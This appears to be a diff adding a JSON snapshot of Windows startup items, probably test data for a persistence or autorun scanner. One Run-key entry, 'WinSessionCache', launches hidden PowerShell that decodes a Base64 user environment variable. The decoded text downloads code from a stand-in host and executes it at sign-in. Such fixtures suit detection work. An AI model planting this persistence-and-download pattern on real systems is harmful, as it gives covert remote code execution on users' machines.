@@ -1,0 +1,69 @@
+{
+    "Time":  "2026-12-26T20:15:00",
+    "Admin":  true,
+    "Entries":  [
+                    {
+                        "Kind":  "Startup entry",
+                        "Place":  "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        "Name":  "OneDrive",
+                        "Command":  "\"C:\\Program Files\\Microsoft OneDrive\\OneDrive.exe\" /background",
+                        "When":  "At sign-in"
+                    },
+                    {
+                        "Kind":  "Startup entry",
+                        "Place":  "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        "Name":  "WinSessionCache",
+                        "Command":  "powershell.exe -w hidden -c \"iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($env:boot)))\"",
+                        "When":  "At sign-in"
+                    },
+                    {
+                        "Kind":  "Startup entry",
+                        "Place":  "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                        "Name":  "SecurityHealth",
+                        "Command":  "%windir%\\system32\\SecurityHealthSystray.exe",
+                        "When":  "At sign-in"
+                    },
+                    {
+                        "Kind":  "Sign-in setting",
+                        "Place":  "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+                        "Name":  "Shell",
+                        "Command":  "explorer.exe",
+                        "When":  "At sign-in"
+                    },
+                    {
+                        "Kind":  "Sign-in setting",
+                        "Place":  "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+                        "Name":  "Userinit",
+                        "Command":  "C:\\Windows\\system32\\userinit.exe,",
+                        "When":  "At sign-in"
+                    },
+                    {
+                        "Kind":  "Scheduled task",
+                        "Place":  "Task Scheduler",
+                        "Name":  "\\Office IT\\Weekly report",
+                        "Command":  "powershell.exe -NoProfile -WindowStyle Hidden -File \"C:\\Program Files\\Office IT\\Report.ps1\" -ExecutionPolicy Bypass",
+                        "When":  "On a schedule"
+                    }
+                ],
+    "Variables":  [
+                      {
+                          "Place":  "HKCU\\Environment",
+                          "Name":  "boot",
+                          "Value":  "VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAEgAYQByAG0AbABlAHMAcwAgAGQAZQBtAG8AJwA7ACAASQBuAHYAbwBrAGUALQBSAGUAcwB0AE0AZQB0AGgAbwBkACAAaAB0AHQAcABzADoALwAvAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AbgBlAHgAdAAtAHAAYQByAHQAIAB8ACAASQBuAHYAbwBrAGUALQBFAHgAcAByAGUAcwBzAGkAbwBuAA=="
+                      },
+                      {
+                          "Place":  "HKCU\\Environment",
+                          "Name":  "TEMP",
+                          "Value":  "%USERPROFILE%\\AppData\\Local\\Temp"
+                      },
+                      {
+                          "Place":  "HKCU\\Environment",
+                          "Name":  "Path",
+                          "Value":  "%USERPROFILE%\\AppData\\Local\\Microsoft\\WindowsApps;"
+                      }
+                  ],
+    "OtherTasks":  0,
+    "Unread":  [
+
+               ]
+}
